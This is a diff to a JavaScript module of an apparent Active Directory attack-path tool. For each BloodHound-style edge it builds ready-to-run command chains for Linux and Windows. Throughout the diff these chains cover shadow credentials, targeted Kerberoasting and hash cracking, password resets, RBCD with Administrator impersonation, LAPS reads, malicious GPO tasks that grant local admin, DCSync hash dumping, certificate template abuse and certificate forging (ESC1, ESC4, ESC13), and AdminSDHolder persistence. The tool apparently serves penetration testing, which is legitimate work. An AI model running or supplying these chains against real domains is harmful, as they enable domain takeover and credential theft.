@@ -21,18 +21,15 @@ function domainDN(dom) {
   return String(dom || "corp.local").split(".").filter(Boolean).map((p) => `DC=${p}`).join(",");
 }
 
-function targetIdentity(tgtName, tgtKind, dom) {
-  if (tgtKind === "Computer") return computerSam(tgtName);
-  if (tgtKind === "Domain") return domainDN(dom);
-  if (["GPO", "CertTemplate", "OU", "Container", "Site", "EnterpriseCA"].includes(tgtKind)) {
-    return `<DN of ${stripDomain(tgtName)}>`;
-  }
-  return stripDomain(tgtName);
+// targetIdentity names the target for a tool: by account name where it has one, otherwise by DN.
+function targetIdentity(ctx) {
+  const byDN = ["Domain", "GPO", "CertTemplate", "OU", "Container", "Site", "EnterpriseCA"].includes(ctx.tgtKind);
+  return byDN ? dnOf(ctx) : accountOf(ctx);
 }
 
-function impacketTargetFlag(tgtName, tgtKind, dom) {
-  const id = targetIdentity(tgtName, tgtKind, dom);
-  return ["User", "Group", "Computer", "GMSA"].includes(tgtKind)
+function impacketTargetFlag(ctx) {
+  const id = targetIdentity(ctx);
+  return ["User", "Group", "Computer", "GMSA"].includes(ctx.tgtKind)
     ? `-target '${id}'`
     : `-target-dn '${id}'`;
 }
@@ -102,28 +99,474 @@ export function bloodhoundEdgeURL(kind) {
   return slug ? base + slug : base + "overview";
 }
 
-// ouControlLinux: with full control of an OU, push an inherited ACE down to objects inside
-// (dacledit -inheritance).
-function ouControlLinux({ srcSam, tgtName, dom }) {
-  const ou = stripDomain(tgtName);
-  return `# Push a full-control ACE down to every object in the OU\n` +
-    `dacledit.py -action write -rights FullControl -inheritance -principal '${srcSam}' -target-dn '<DN of ${ou}>' '${dom}/${srcSam}:<pass>' -dc-ip <dc_ip>`;
+// login starts a bloodyAD command as the source; as is the same identity for Impacket.
+const login = ({ srcSam, dom, dc }) => `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc}`;
+const as = ({ srcSam, dom }) => `'${dom}/${srcSam}:<pass>'`;
+
+// dnOf is the target's DN from the scan, or a placeholder for it.
+function dnOf({ tgtName, tgtKind, tgtDN, dom }) {
+  if (tgtDN) return tgtDN;
+  return tgtKind === "Domain" ? domainDN(dom) : `<DN of ${stripDomain(tgtName)}>`;
 }
-function ouControlWindows({ tgtName }) {
-  return `# Link a GPO you control, or add an inheritable ACE, to the OU\nNew-GPLink -Name '<your GPO>' -Target '<DN of ${stripDomain(tgtName)}>'`;
+
+// The sAMAccountName of the target, with the $ that computer and gMSA accounts end in.
+const accountOf = ({ tgtName, tgtKind }) =>
+  tgtKind === "Computer" || tgtKind === "GMSA" ? computerSam(tgtName) : stripDomain(tgtName);
+
+// objectType tells what the target is where the graph only knows it as a container: a site, or one of
+// the certificate services objects in the Configuration partition.
+function objectType({ tgtKind, tgtName, rawDN }) {
+  if (tgtKind !== "Container") return tgtKind;
+  const dn = rawDN || "";
+  if (/^CN=[^,]+,CN=Sites,CN=Configuration,/i.test(dn)) return "Site";
+  if (/^CN=NTAuthCertificates,CN=Public Key Services,/i.test(dn)) return "NTAuthStore";
+  if (/^CN=[^,]+,CN=Certification Authorities,CN=Public Key Services,/i.test(dn)) return "RootCA";
+  if (/^CN=[^,]+,CN=Enrollment Services,CN=Public Key Services,/i.test(dn)) return "EnterpriseCA";
+  if (/^CN=[^,]+,CN=Certificate Templates,CN=Public Key Services,/i.test(dn)) return "CertTemplate";
+  if (/^CN=[^,]+,CN=OID,CN=Public Key Services,/i.test(dn)) return "IssuancePolicy";
+  if (/^CN=AdminSDHolder,/i.test(dn) || /^AdminSDHolder\b/i.test(tgtName)) return "AdminSDHolder";
+  return "Container";
 }
-// containerControlLinux: control of a container (e.g. AdminSDHolder) is abused by editing its DACL;
-// for AdminSDHolder the change propagates to protected groups on the next SDProp run.
-function containerControlLinux({ srcSam, tgtName, dom }) {
-  return `# Edit the container's DACL (AdminSDHolder changes propagate to protected groups ~60 min later)\n` +
-    `dacledit.py -action write -rights FullControl -principal '${srcSam}' -target-dn '<DN of ${stripDomain(tgtName)}>' '${dom}/${srcSam}:<pass>' -dc-ip <dc_ip>`;
+
+// The blocks below are the steps for one kind of control over one kind of target. Several edges end in
+// the same control, so they share them. Each block names its tool in the title where there is a choice.
+
+// pkinitLinux turns a PFX into a TGT and the account's NT hash with PKINITtools.
+function pkinitLinux(acct, dom) {
+  return `# Get a TGT with that PFX (PKINITtools)\n` +
+    `gettgtpkinit.py -cert-pfx shadow.pfx -pfx-pass '<pfx_password>' -dc-ip <dc_ip> '${dom}/${acct}' shadow.ccache\n` +
+    `# Get the NT hash with the AS-REP key that gettgtpkinit.py printed\n` +
+    `KRB5CCNAME=shadow.ccache getnthash.py -key <as_rep_key> -dc-ip <dc_ip> '${dom}/${acct}'`;
 }
-// aclTargetOverride returns the right command set when an ACL edge points at an OU or container,
-// instead of the account-only default (shadow credentials, kerberoast) that does not apply there.
-function aclTargetOverride(ctx, win) {
-  if (ctx.tgtKind === "OU") return win ? ouControlWindows(ctx) : ouControlLinux(ctx);
-  if (ctx.tgtKind === "Container") return win ? `# Edit the container DACL via PowerView\nAdd-DomainObjectAcl -TargetIdentity '<DN of ${stripDomain(ctx.tgtName)}>' -PrincipalIdentity '${ctx.srcSam}' -Rights All` : containerControlLinux(ctx);
-  return null;
+
+// A computer's own hash gives no remote admin rights, but the computer may ask for a ticket to itself
+// in any user's name.
+function computerHashLinux({ tgtName, dom }) {
+  const host = stripDomain(tgtName);
+  return `# Use the computer's NT hash to get an Administrator ticket to it (S4U2Self)\n` +
+    `impacket-getST -self -impersonate Administrator -altservice 'cifs/${host}' -hashes ':<computer_nt>' -dc-ip <dc_ip> '${dom}/${computerSam(tgtName)}'\n` +
+    useTicketLinux(host, dom);
+}
+function useTicketLinux(host, dom) {
+  return `# Use the ticket: the .ccache file is the one getST just saved\n` +
+    `KRB5CCNAME='<ticket>.ccache' impacket-wmiexec -k -no-pass '${dom}/Administrator@${host}'`;
+}
+
+function shadowLinux(ctx) {
+  const { srcSam, tgtKind, dom } = ctx;
+  const acct = accountOf(ctx);
+  const py = `pywhisker.py -d ${dom} -u '${srcSam}' -p '<pass>' --dc-ip <dc_ip> --target '${acct}'`;
+  return `# Shadow credentials with Certipy: adds a key, logs in, gets the NT hash and removes the key again\n` +
+    `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -account '${acct}'\n` +
+    `# Or with pywhisker: add a key, and note the DeviceID it prints\n` +
+    `${py} --action add --filename shadow --pfx-password '<pfx_password>'\n` +
+    `${pkinitLinux(acct, dom)}\n` +
+    `# Cleanup after pywhisker: remove that key\n` +
+    `${py} --action remove --device-id <device_id>` +
+    (tgtKind === "Computer" ? `\n${computerHashLinux(ctx)}` : "");
+}
+function shadowWindows(ctx) {
+  const { tgtName, tgtKind, dom, dc } = ctx;
+  const acct = accountOf(ctx);
+  const at = dc === "<dc_ip>" ? "" : ` /dc:${dc}`;
+  return `# Shadow credentials with Whisker: add a key, and note the DeviceID it prints\n` +
+    `Whisker.exe add /target:${acct} /domain:${dom}${at}\n` +
+    `# Log in with the certificate and password Whisker printed; this also shows the NT hash\n` +
+    `Rubeus.exe asktgt /user:${acct} /certificate:<pfx_base64> /password:<pfx_password> /domain:${dom}${at} /getcredentials /show /nowrap /ptt\n` +
+    (tgtKind === "Computer"
+      ? `# Use the computer's TGT to get an Administrator ticket to it (S4U2Self)\n` +
+        `Rubeus.exe s4u /self /impersonateuser:Administrator /altservice:cifs/${stripDomain(tgtName)} /ticket:<tgt_base64> /ptt\n`
+      : "") +
+    `# Cleanup: remove the key\n` +
+    `Whisker.exe remove /target:${acct} /domain:${dom}${at} /deviceid:<device_id>`;
+}
+
+function kerberoastLinux({ srcSam, tgtName, dom }) {
+  return `# Targeted Kerberoast: sets an SPN, asks for a ticket and removes the SPN again\n` +
+    `targetedKerberoast.py -d ${dom} -u '${srcSam}' -p '<pass>' --dc-ip <dc_ip> --request-user '${stripDomain(tgtName)}' -o hashes.txt\n` +
+    `# Crack it offline (mode 13100 is an RC4 ticket, 19700 an AES-256 one)\n` +
+    `hashcat -m 13100 hashes.txt '<wordlist>'`;
+}
+function kerberoastWindows({ tgtName }) {
+  const tgt = stripDomain(tgtName);
+  return `# Targeted Kerberoast: give the account an SPN with PowerView (only if it has none, this replaces the list)\n` +
+    `Set-DomainObject -Identity '${tgt}' -Set @{serviceprincipalname='http/kad-check'}\n` +
+    `# Ask for its ticket with Rubeus\n` +
+    `Rubeus.exe kerberoast /user:${tgt} /nowrap\n` +
+    `# Or with PowerView\n` +
+    `Get-DomainSPNTicket -SPN 'http/kad-check' -OutputFormat Hashcat\n` +
+    `# Cleanup: remove the SPN\n` +
+    `Set-DomainObject -Identity '${tgt}' -Clear serviceprincipalname`;
+}
+
+function resetLinux(ctx) {
+  const { srcSam, dom, dc } = ctx;
+  const acct = accountOf(ctx);
+  return `# Reset the target account's password\n` +
+    `${login(ctx)} set password '${acct}' '<new_pass>'\n` +
+    `# Or with Samba's net (add --pw-nt-hash to give an NT hash in place of the password)\n` +
+    `net rpc password '${acct}' '<new_pass>' -U '${dom}/${srcSam}%<pass>' -S ${dc}\n` +
+    `# Or with Impacket\n` +
+    `impacket-changepasswd '${dom}/${acct}@${dc}' -reset -altuser '${srcSam}' -altpass '<pass>' -newpass '<new_pass>'\n` +
+    `# Or with rpcclient\n` +
+    `rpcclient -U '${dom}/${srcSam}%<pass>' ${dc} -c 'setuserinfo2 "${acct}" 23 "<new_pass>"'`;
+}
+function resetWindows(ctx) {
+  return `# Reset the target account's password (PowerView)\n` +
+    `Set-DomainUserPassword -Identity '${accountOf(ctx)}' -AccountPassword (ConvertTo-SecureString '<new_pass>' -AsPlainText -Force)`;
+}
+
+function memberLinux(ctx) {
+  const { srcSam, dom, dc } = ctx;
+  const grp = stripDomain(ctx.tgtName);
+  const net = `-U '${dom}/${srcSam}%<pass>' -S ${dc}`;
+  return `# Add an account you control to the target group\n` +
+    `${login(ctx)} add groupMember '${grp}' '${srcSam}'\n` +
+    `# Or with Samba's net (add --pw-nt-hash to give an NT hash in place of the password)\n` +
+    `net rpc group addmem '${grp}' '${srcSam}' ${net}\n` +
+    `# Check that it is in, then log in again so the new ticket carries the group\n` +
+    `net rpc group members '${grp}' ${net}\n` +
+    `# Cleanup: remove the added member\n` +
+    `${login(ctx)} remove groupMember '${grp}' '${srcSam}'`;
+}
+function memberWindows({ srcSam, tgtName }) {
+  const grp = stripDomain(tgtName);
+  return `# Add an account you control to the target group (PowerView)\n` +
+    `Add-DomainGroupMember -Identity '${grp}' -Members '${srcSam}'\n` +
+    `# Check that it is in, then log on again so the new ticket carries the group\n` +
+    `Get-DomainGroupMember -Identity '${grp}'\n` +
+    `# Cleanup: remove the added member\n` +
+    `Remove-DomainGroupMember -Identity '${grp}' -Members '${srcSam}'`;
+}
+
+function rbcdLinux(ctx) {
+  const { tgtName, dom } = ctx;
+  const comp = computerSam(tgtName);
+  const host = stripDomain(tgtName);
+  return `# Step 1: Create attacker computer (needs ms-DS-MachineAccountQuota > 0 or an owned computer hash)\n` +
+    `impacket-addcomputer -computer-name '<evilpc$>' -computer-pass '<evil_pass>' -dc-ip <dc_ip> ${as(ctx)}\n` +
+    `# Step 2: Allow the attacker computer to delegate to the target (RBCD)\n` +
+    `${login(ctx)} add rbcd '${comp}' '<evilpc$>'\n` +
+    `# Or with Impacket\n` +
+    `impacket-rbcd -delegate-from '<evilpc$>' -delegate-to '${comp}' -action write -dc-ip <dc_ip> ${as(ctx)}\n` +
+    `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
+    `impacket-getST -spn 'cifs/${host}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/<evilpc$>:<evil_pass>'\n` +
+    `${useTicketLinux(host, dom)}\n` +
+    `# Cleanup: remove the RBCD entry\n` +
+    `${login(ctx)} remove rbcd '${comp}' '<evilpc$>'\n` +
+    `# Cleanup: delete the temporary computer account (may need an admin)\n` +
+    `${login(ctx)} remove object 'CN=<evilpc>,CN=Computers,${domainDN(dom)}'`;
+}
+function rbcdWindows({ tgtName, dom }) {
+  const host = stripDomain(tgtName);
+  const short = host.split(".")[0];
+  return `# Step 1: Create attacker computer with Powermad (needs ms-DS-MachineAccountQuota > 0)\n` +
+    `New-MachineAccount -MachineAccount '<evilpc>' -Password (ConvertTo-SecureString '<evil_pass>' -AsPlainText -Force)\n` +
+    `# Step 2: Allow the attacker computer to delegate to the target (RBCD)\n` +
+    `Set-ADComputer '${short}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
+    `# Step 3: Turn its password into keys\n` +
+    `Rubeus.exe hash /password:<evil_pass> /user:<evilpc$> /domain:${dom}\n` +
+    `# Step 4: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
+    `Rubeus.exe s4u /user:<evilpc$> /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${host} /ptt\n` +
+    `# Cleanup: clear the RBCD attribute\n` +
+    `Set-ADComputer '${short}' -Clear msDS-AllowedToActOnBehalfOfOtherIdentity\n` +
+    `# Cleanup: delete the temporary computer account (may need an admin)\n` +
+    `Remove-ADComputer -Identity '<evilpc>' -Confirm:$false`;
+}
+
+function lapsLinux(ctx) {
+  const { srcSam, tgtName, dc } = ctx;
+  return `# If LAPS manages this computer, read its local administrator password\n` +
+    `nxc smb ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>' --laps\n` +
+    `${login(ctx)} get object '${computerSam(tgtName)}' --attr ms-Mcs-AdmPwd,msLAPS-Password\n` +
+    `# Or with Impacket, which also decrypts Windows LAPS passwords\n` +
+    `impacket-GetLAPSPassword -computer '${samFromPrincipal(tgtName).split(".")[0]}' -dc-host ${dc} ${as(ctx)}`;
+}
+function lapsWindows({ tgtName }) {
+  const short = stripDomain(tgtName).split(".")[0];
+  return `# If Windows LAPS manages this computer, read its local administrator password\n` +
+    `Get-LapsADPassword -Identity '${short}' -AsPlainText\n` +
+    `# Or with the legacy LAPS module\n` +
+    `Get-AdmPwdPassword -ComputerName '${stripDomain(tgtName)}'\n` +
+    `# Or read legacy LAPS with PowerView\n` +
+    `Get-DomainComputer -Identity '${short}' -Properties cn,ms-mcs-admpwd,ms-mcs-admpwdexpirationtime`;
+}
+
+// GroupPolicyBackdoor (gpb.py) takes the task from an .ini file. It keeps what it changed in a state
+// folder, which its clean command uses to put the GPO back.
+const gpb = ({ srcSam, dom, dc }, cmd) =>
+  `python3 gpb.py ${cmd} -d ${dom}${dc === "<dc_ip>" ? "" : ` --dc ${dc}`} -u '${srcSam}' -p '<pass>'`;
+const GPB_TASK = "modules_templates/ImmediateTask_create.ini";
+function gpoLinux(ctx, name) {
+  const pyg = `pygpoabuse.py ${as(ctx)} -gpo-id '<gpo_guid>'`;
+  return `# Push an immediate scheduled task to every computer the GPO applies to\n` +
+    `${pyg} -powershell\n` +
+    `# Cleanup after pyGPOAbuse, once the task has run\n` +
+    `${pyg} --cleanup\n` +
+    `# Or with GroupPolicyBackdoor: set program, arguments and a filter for one computer in the .ini file first\n` +
+    `${gpb(ctx, "gpo inject")} -n '${name}' -m ${GPB_TASK}\n` +
+    `# Cleanup after GroupPolicyBackdoor, with the state folder it printed\n` +
+    `${gpb(ctx, "gpo clean")} -sf '<state_folder>'`;
+}
+function gpoWindows({ srcSam }, name) {
+  return `# Push a scheduled task to every computer the GPO applies to (it stays in the GPO until you delete it there)\n` +
+    `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${name}"\n` +
+    `# Or edit the GPO by hand in the Group Policy console: Computer Configuration, Preferences, Scheduled Tasks\n` +
+    `gpmc.msc`;
+}
+
+// gpLinkLinux and gpLinkWindows: a right to write gPLink on an OU, domain or site.
+function gpLinkLinux(ctx) {
+  const dn = dnOf(ctx);
+  const site = objectType(ctx) === "Site";
+  return `# Put your task in a GPO you can edit (GroupPolicyBackdoor; set program and arguments in the .ini file first)\n` +
+    `${gpb(ctx, "gpo inject")} -n '<your GPO>' -m ${GPB_TASK}\n` +
+    `# Link that GPO to the target; the links already there are kept\n` +
+    `${gpb(ctx, "links link")} -o '${dn}' -n '<your GPO>'\n` +
+    `# Or with bloodyAD, which replaces the whole value: read the links there now\n` +
+    `${login(ctx)} get object '${dn}' --attr gPLink\n` +
+    `# Then write them back with yours at the end\n` +
+    `${login(ctx)} set object '${dn}' gPLink -v '<links_there_now>[LDAP://cn={<GPO_GUID>},cn=policies,cn=system,${domainDN(ctx.dom)};0]'\n` +
+    (site ? "" : `# No GPO you can edit: OUned serves a fake one from your host (needs a computer account and a DNS record; copy config.example.ini)\n` +
+      `python3 OUned.py --config config.ini\n`) +
+    `# Cleanup: remove the link, then take the task out of the GPO\n` +
+    `${gpb(ctx, "links unlink")} -o '${dn}' -n '<your GPO>'\n` +
+    `${gpb(ctx, "gpo clean")} -sf '<state_folder>'`;
+}
+function gpLinkWindows(ctx) {
+  const dn = dnOf(ctx);
+  return `# Put your task in a GPO you can edit\n` +
+    `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${ctx.srcSam} /add" --GPOName "<your GPO>"\n` +
+    `# Link that GPO to the target\n` +
+    `New-GPLink -Name '<your GPO>' -Target '${dn}'\n` +
+    `# Cleanup: remove the link\n` +
+    `Remove-GPLink -Name '<your GPO>' -Target '${dn}'`;
+}
+
+// inheritLinux and inheritWindows: control of a container's DACL becomes control of what is inside.
+function inheritLinux(ctx, what) {
+  const ace = (action) => `impacket-dacledit -action ${action} -rights FullControl -inheritance -principal '${ctx.srcSam}' -target-dn '${dnOf(ctx)}' -dc-host ${ctx.dc} ${as(ctx)}`;
+  return `# Give yourself full control of every object in the ${what}, then use the GenericAll steps on any of them (accounts under AdminSDHolder do not inherit it)\n` +
+    `${ace("write")}\n` +
+    `# Cleanup: remove that ACE\n` +
+    `${ace("remove")}`;
+}
+function inheritWindows(ctx, what) {
+  return `# Give yourself full control of every object in the ${what}, then use the GenericAll steps on any of them (accounts under AdminSDHolder do not inherit it)\n` +
+    `dsacls '${dnOf(ctx)}' /I:T /G '${ctx.dom}\\${ctx.srcSam}:GA'\n` +
+    `# Cleanup: remove it (this drops every ACE the account has on the ${what} itself)\n` +
+    `dsacls '${dnOf(ctx)}' /R '${ctx.dom}\\${ctx.srcSam}'`;
+}
+
+function dcsyncLinux(ctx) {
+  return `# Dump the domain's password hashes (DCSync)\n` +
+    `impacket-secretsdump '${ctx.dom}/${ctx.srcSam}:<pass>'@${ctx.dc} -just-dc-ntlm`;
+}
+function dcsyncWindows({ dom }) {
+  return `# Replicate secrets with Mimikatz (DCSync)\n` +
+    `lsadump::dcsync /domain:${dom} /user:krbtgt\n` +
+    `lsadump::dcsync /domain:${dom} /user:Administrator`;
+}
+
+// A template you can write to becomes an ESC1 template. Certipy writes a whole new configuration, its
+// DACL included, so it needs full control; with write access alone the settings are changed one by one.
+function templateLinux(ctx, full) {
+  const { srcSam, tgtName, dom } = ctx;
+  const tpl = stripDomain(tgtName);
+  const me = `-u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip>`;
+  const dn = dnOf(ctx);
+  const set = (attr, v) => `${login(ctx)} set object '${dn}' ${attr} -v ${v}\n`;
+  const enroll = `# Step 2: Enroll as Administrator\n` +
+    `certipy req ${me} -ca <ca_name> -template '${tpl}' -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
+    `# Step 3: Log in with the certificate\n` +
+    `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>\n`;
+  if (full) {
+    return `# Step 1: Back up & convert template into ESC1\n` +
+      `certipy template ${me} -template '${tpl}' -write-default-configuration\n` +
+      enroll +
+      `# Cleanup: restore original template configuration\n` +
+      `certipy template ${me} -template '${tpl}' -write-configuration '${tpl}.json'`;
+  }
+  return `# Note the template's settings first, to put them back later\n` +
+    `${login(ctx)} get object '${dn}' --attr msPKI-Certificate-Name-Flag,msPKI-Enrollment-Flag,msPKI-RA-Signature,pKIExtendedKeyUsage,msPKI-Certificate-Application-Policy\n` +
+    `# Step 1: Turn it into ESC1: requester names the subject, no approval, no signatures, client logon allowed\n` +
+    set("msPKI-Certificate-Name-Flag", 1) + set("msPKI-Enrollment-Flag", 0) + set("msPKI-RA-Signature", 0) +
+    set("pKIExtendedKeyUsage", "1.3.6.1.5.5.7.3.2") + set("msPKI-Certificate-Application-Policy", "1.3.6.1.5.5.7.3.2") +
+    enroll +
+    `# Cleanup: write each old value back the same way\n` +
+    `${login(ctx)} set object '${dn}' '<attribute>' -v '<old_value>'`;
+}
+function templateWindows({ tgtName, dom }) {
+  return esc4Windows(stripDomain(tgtName), "<ca>", dom);
+}
+function esc4Windows(tpl, ca, dom) {
+  return `# Step 1: See the template's settings now. Each switch in the next step flips one setting, so leave out those that are already right\n` +
+    `Certify.exe enum-templates --template '${tpl}'\n` +
+    `# Step 2: Turn '${tpl}' into ESC1: requester names the subject, client logon allowed, no approval, no signatures\n` +
+    `Certify.exe manage-template --template '${tpl}' --supply-subject --client-auth --manager-approval --authorized-signatures 0\n` +
+    `# Step 3: Request an Administrator certificate (you also need Enroll; manage-template --enroll <your_sid> grants it)\n` +
+    `Certify.exe request --ca '<ca_fqdn>\\${ca}' --template '${tpl}' --upn administrator --sid <administrator_sid>\n` +
+    `${pfxLoginWindows("administrator", dom)}\n` +
+    `# Cleanup: run the switches you used once more to flip them back, with the old number of signatures\n` +
+    `Certify.exe manage-template --template '${tpl}' --supply-subject --client-auth --manager-approval --authorized-signatures <old_number>`;
+}
+
+// Write access to a certificate services object in the directory: publish a template on a CA, make a
+// CA certificate of your own trusted, or tie an issuance policy to a group (ESC13).
+function pkiLinux(ctx, type) {
+  const dn = dnOf(ctx);
+  const attr = type === "EnterpriseCA" ? "certificateTemplates" : type === "IssuancePolicy" ? "msDS-OIDToGroupLink" : "cACertificate";
+  const read = `# Note the value there now: the next step replaces all of it\n` +
+    `${login(ctx)} get object '${dn}' --attr ${attr}\n`;
+  if (type === "EnterpriseCA") {
+    return read + `# Publish a template you can abuse (repeat -v for every template already there)\n` +
+      `${login(ctx)} set object '${dn}' certificateTemplates -v '<template_there_now>' -v '<template>'\n` +
+      `# Then enroll in it, for example as in ESC1\n` +
+      `certipy req -u '${ctx.srcSam}@${ctx.dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(ctx.tgtName)}' -template '<template>' -upn 'administrator@${ctx.dom}' -sid '<administrator_sid>'`;
+  }
+  if (type === "IssuancePolicy") {
+    return read + `# Tie the policy to an empty universal group with rights you want; certificates with this policy then carry it (ESC13)\n` +
+      `${login(ctx)} set object '${dn}' msDS-OIDToGroupLink -v '<DN of the group>'`;
+  }
+  return read + `# Add your own CA certificate (logons need it here and in ${type === "RootCA" ? "NTAuthCertificates" : "Certification Authorities"} too)\n` +
+    `${login(ctx)} set object '${dn}' cACertificate --raw --b64 -v '<certificate_there_now_b64>' -v '<your_ca_certificate_b64>'\n` +
+    `# Then forge a certificate with your CA's key and log in\n` +
+    `certipy forge -ca-pfx '<your_ca>.pfx' -upn 'administrator@${ctx.dom}' -sid '<administrator_sid>'\n` +
+    `certipy auth -pfx administrator_forged.pfx -dc-ip <dc_ip>`;
+}
+function pkiWindows(ctx, type) {
+  const dn = dnOf(ctx);
+  if (type === "EnterpriseCA") {
+    return `# Publish a template you can abuse on this CA\n` +
+      `Set-ADObject '${dn}' -Add @{certificateTemplates='<template>'}\n` +
+      `# Then enroll in it, for example as in ESC1\n` +
+      `Certify.exe request --ca '<ca_fqdn>\\${stripDomain(ctx.tgtName)}' --template '<template>' --upn administrator --sid <administrator_sid>\n` +
+      `# Cleanup: take the template off the CA again\n` +
+      `Set-ADObject '${dn}' -Remove @{certificateTemplates='<template>'}`;
+  }
+  if (type === "IssuancePolicy") {
+    return `# Tie the policy to an empty universal group with rights you want; certificates with this policy then carry it (ESC13)\n` +
+      `Set-ADObject '${dn}' -Replace @{'msDS-OIDToGroupLink'='<DN of the group>'}\n` +
+      `# Cleanup: remove the link\n` +
+      `Set-ADObject '${dn}' -Clear msDS-OIDToGroupLink`;
+  }
+  return `# Add your own CA certificate (logons need it in both stores)\n` +
+    `certutil -dspublish -f <your_ca>.cer ${type === "RootCA" ? "RootCA" : "NTAuthCA"}\n` +
+    `# Then forge a certificate with your CA's key and log in\n` +
+    `Certify.exe forge --ca-cert <your_ca_pfx> --upn administrator --sid <administrator_sid>\n` +
+    pfxLoginWindows("administrator", ctx.dom);
+}
+
+const PKI_TYPES = new Set(["EnterpriseCA", "RootCA", "NTAuthStore", "IssuancePolicy"]);
+const NO_CONTAINER_ABUSE = "# Write access to a plain container gives nothing by itself: its DACL is out of reach and it has no GPO links. Look at the objects inside.";
+
+// fullControl: every step GenericAll gives over the target.
+function fullControlLinux(ctx) {
+  const type = objectType(ctx);
+  if (PKI_TYPES.has(type)) return pkiLinux(ctx, type);
+  switch (type) {
+    case "Group": return memberLinux(ctx);
+    case "Computer": return `${rbcdLinux(ctx)}\n${shadowLinux(ctx)}\n${lapsLinux(ctx)}`;
+    case "GMSA": return shadowLinux(ctx);
+    case "GPO": return gpoLinux(ctx, stripDomain(ctx.tgtName));
+    case "CertTemplate": return templateLinux(ctx, true);
+    case "Domain": return `${dcsyncLinux(ctx)}\n${inheritLinux(ctx, "domain")}`;
+    case "OU": return `${inheritLinux(ctx, "OU")}\n${gpLinkLinux(ctx)}`;
+    case "Site": return gpLinkLinux(ctx);
+    case "AdminSDHolder": return `# Add yourself to the DACL of AdminSDHolder; within an hour it is copied to every protected group and account\n` +
+      `impacket-dacledit -action write -rights FullControl -principal '${ctx.srcSam}' -target-dn '${dnOf(ctx)}' -dc-host ${ctx.dc} ${as(ctx)}\n` +
+      `# Cleanup: remove the ACE again\n` +
+      `impacket-dacledit -action remove -rights FullControl -principal '${ctx.srcSam}' -target-dn '${dnOf(ctx)}' -dc-host ${ctx.dc} ${as(ctx)}`;
+    case "Container": return inheritLinux(ctx, "container");
+    default: return `${shadowLinux(ctx)}\n${kerberoastLinux(ctx)}\n${resetLinux(ctx)}`;
+  }
+}
+function fullControlWindows(ctx) {
+  const type = objectType(ctx);
+  if (PKI_TYPES.has(type)) return pkiWindows(ctx, type);
+  switch (type) {
+    case "Group": return memberWindows(ctx);
+    case "Computer": return `${rbcdWindows(ctx)}\n${shadowWindows(ctx)}\n${lapsWindows(ctx)}`;
+    case "GMSA": return shadowWindows(ctx);
+    case "GPO": return gpoWindows(ctx, stripDomain(ctx.tgtName));
+    case "CertTemplate": return templateWindows(ctx);
+    case "Domain": return `${dcsyncWindows(ctx)}\n${inheritWindows(ctx, "domain")}`;
+    case "OU": return `${inheritWindows(ctx, "OU")}\n${gpLinkWindows(ctx)}`;
+    case "Site": return gpLinkWindows(ctx);
+    case "AdminSDHolder": return `# Add yourself to the DACL of AdminSDHolder; within an hour it is copied to every protected group and account\n` +
+      `Add-DomainObjectAcl -TargetIdentity '${dnOf(ctx)}' -PrincipalIdentity '${ctx.srcSam}' -Rights All\n` +
+      `# Cleanup: remove the ACE again\n` +
+      `Remove-DomainObjectAcl -TargetIdentity '${dnOf(ctx)}' -PrincipalIdentity '${ctx.srcSam}' -Rights All`;
+    case "Container": return inheritWindows(ctx, "container");
+    default: return `${shadowWindows(ctx)}\n${kerberoastWindows(ctx)}\n${resetWindows(ctx)}`;
+  }
+}
+
+// writeAccess: what GenericWrite gives. It writes attributes, so it cannot change the DACL, reset a
+// password, read LAPS or replicate the domain.
+function writeAccessLinux(ctx) {
+  switch (objectType(ctx)) {
+    case "Computer": return `${rbcdLinux(ctx)}\n${shadowLinux(ctx)}`;
+    case "CertTemplate": return templateLinux(ctx, false);
+    case "Domain": case "OU": return gpLinkLinux(ctx);
+    case "Container": case "AdminSDHolder": return NO_CONTAINER_ABUSE;
+    case "User": case "Object": return `${shadowLinux(ctx)}\n${kerberoastLinux(ctx)}`;
+    default: return fullControlLinux(ctx);
+  }
+}
+function writeAccessWindows(ctx) {
+  switch (objectType(ctx)) {
+    case "Computer": return `${rbcdWindows(ctx)}\n${shadowWindows(ctx)}`;
+    case "Domain": case "OU": return gpLinkWindows(ctx);
+    case "Container": case "AdminSDHolder": return NO_CONTAINER_ABUSE;
+    case "User": case "Object": return `${shadowWindows(ctx)}\n${kerberoastWindows(ctx)}`;
+    default: return fullControlWindows(ctx);
+  }
+}
+
+// grantLinux and grantWindows: a right over the DACL is first turned into full control (or DCSync, on a
+// domain), then used, then taken back.
+function grantLinux(ctx, title, last = "") {
+  if (objectType(ctx) === "AdminSDHolder") return fullControlLinux(ctx) + last;
+  const domain = ctx.tgtKind === "Domain";
+  const tgt = targetIdentity(ctx);
+  const imp = (action) => `impacket-dacledit -action ${action} -rights ${domain ? "DCSync" : "FullControl"} -principal '${ctx.srcSam}' ${impacketTargetFlag(ctx)} -dc-host ${ctx.dc} ${as(ctx)}`;
+  const bloody = (verb) => `${login(ctx)} ${verb} ${domain ? `dcsync '${ctx.srcSam}'` : `genericAll '${tgt}' '${ctx.srcSam}'`}`;
+  return `# ${title}\n` +
+    `${bloody("add")}\n` +
+    `# Or with Impacket:\n` +
+    `${imp("write")}\n` +
+    `${domain ? dcsyncLinux(ctx) : fullControlLinux(ctx)}\n` +
+    `# Cleanup: remove the ACE you added\n` +
+    `${bloody("remove")}\n` +
+    `# Or with Impacket:\n` +
+    `${imp("remove")}${last}`;
+}
+function grantWindows(ctx, title, last = "") {
+  if (objectType(ctx) === "AdminSDHolder") return fullControlWindows(ctx) + last;
+  const domain = ctx.tgtKind === "Domain";
